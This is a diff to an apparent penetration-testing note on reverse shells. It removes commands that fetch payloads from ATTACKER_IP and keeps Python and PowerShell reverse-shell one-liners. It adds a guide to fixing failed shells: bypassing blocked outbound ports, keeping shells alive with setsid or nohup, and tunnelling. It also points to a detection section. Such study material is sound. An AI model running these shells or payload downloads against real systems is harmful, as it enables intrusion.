@@ -177,37 +177,7 @@ rlwrap nc -lvnp 4444
 
 Adds command history (up/down arrows) and basic tab completion. Combine with the Python stabilisation steps above.
 
-### Transferring files to the target
-
-Serve the file from your machine, then download it on the target. Works for socat, payloads, or any tool.
-
-```bash
-# Attacker — serve files from current directory
-sudo python3 -m http.server 80
-```
-
-**Linux target:**
-
-```bash
-wget http://ATTACKER_IP/payload -O /tmp/payload && chmod +x /tmp/payload
-# or
-curl http://ATTACKER_IP/payload -o /tmp/payload
-```
-
-**Windows target:**
-
-```powershell
-# PowerShell — download to disk
-powershell "(New-Object System.Net.WebClient).Downloadfile('http://ATTACKER_IP/shell.exe','shell.exe')"
-
-# PowerShell — Invoke-WebRequest
-Invoke-WebRequest -Uri http://ATTACKER_IP/shell.exe -OutFile C:\Windows\Temp\shell.exe
-
-# certutil — works when PowerShell is restricted
-certutil -urlcache -split -f http://ATTACKER_IP/shell.exe shell.exe
-```
-
-`certutil` is a built-in Windows certificate utility — the download feature is a side effect, making it useful when PowerShell is blocked or monitored.
+Getting files onto the target and back, with and without `curl`, is in [[File Transfers]].
 
 ---
 
@@ -276,6 +246,8 @@ python3 -c 'import socket,os,pty;s=socket.socket();s.connect(("ATTACKER_IP",4444
 powershell -c "$client = New-Object System.Net.Sockets.TCPClient('ATTACKER_IP',4444);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
 ```
 
+This short form hides error messages, and one command that throws an error ends it. [[Windows Shells]] explains the loop and has a version without these two problems.
+
 ### Nishang (PowerShell framework)
 
 Download `Invoke-PowerShellTcp.ps1` from nishang, serve it, and execute on target:
@@ -298,6 +270,36 @@ Bookmark [revshells.com](https://www.revshells.com/) for quick one-liners in any
 
 ---
 
+## When No Shell Arrives
+
+Don't try the next ten one-liners at random. Find out **which step** fails:
+
+![First check whether the command runs at all, then whether a packet arrives at your side, then whether the connection stays open, then whether the shell answers](../Attachments/figures/shell-no-connection.svg)
+
+**1. Does your command run?** Use one whose effect you can see without a connection: `sleep 10` delays the answer, `id > /tmp/x` leaves a file.
+
+**2. Does anything reach you?** Watch the network and not only the listener:
+
+```bash
+sudo tcpdump -ni tun0 'tcp port 4444 or icmp'
+```
+
+**3. Read the symptom:**
+
+| What you see | Usual reason |
+|--------------|--------------|
+| No packet at all | Outbound port blocked. Try 443, 80, 53. Or the address is wrong: on a VPN it is the one of `tun0` |
+| A packet, but no connection in netcat | Your own firewall, or the listener runs on another port or address |
+| Connects and closes at once | The program after the connection doesn't exist or fails. Write `/bin/sh` instead of `/bin/bash`, check `which` |
+| `Bad fd number` or `Syntax error` | The line was run by `sh` and not by `bash`. Wrap it in `bash -c '...'` |
+| Connects, but no prompt | Often fine. Type `id`. A shell without a terminal shows no prompt |
+| Works for a minute, then ends | The parent was stopped, for example a web request with a time limit. Start it with `setsid` or `nohup ... &` |
+| Works by hand, not through the web page | Special characters were lost. `&`, `+` and `;` need URL encoding, or send the command as Base64 |
+
+If nothing gets out on any port, turn it round: a bind shell, a [[Web Shells|web shell]] that works inside the requests you can already make, or a tunnel over the web port, see [[Chisel]].
+
+---
+
 ## Detection
 
 - A shell or interpreter whose standard input and output are a **network socket**: `ls -l /proc/<pid>/fd` shows `0`, `1`, and `2` pointing to the same `socket:[...]`.
@@ -309,10 +311,14 @@ Bookmark [revshells.com](https://www.revshells.com/) for quick one-liners in any
 
 ## Related Notes
 
+- [[Windows Shells]] — PowerShell, ConPTY and what Windows records
+- [[File Transfers]] — tools in, results out
+- [[Restricted Shells]] — when the account only has a limited shell
 - [[Web Shells]] — PHP, ASP, JSP webshells for HTTP-based access
 - [[Post-Shell Actions]] — credential hunting, account creation after getting a shell
 - [[Msfvenom]] — generating payloads with Metasploit
 - [[Meterpreter]] — advanced post-exploitation shell
+- [[Linux Processes]] — how to recognize a remote shell by its open files
 
 ## References
 
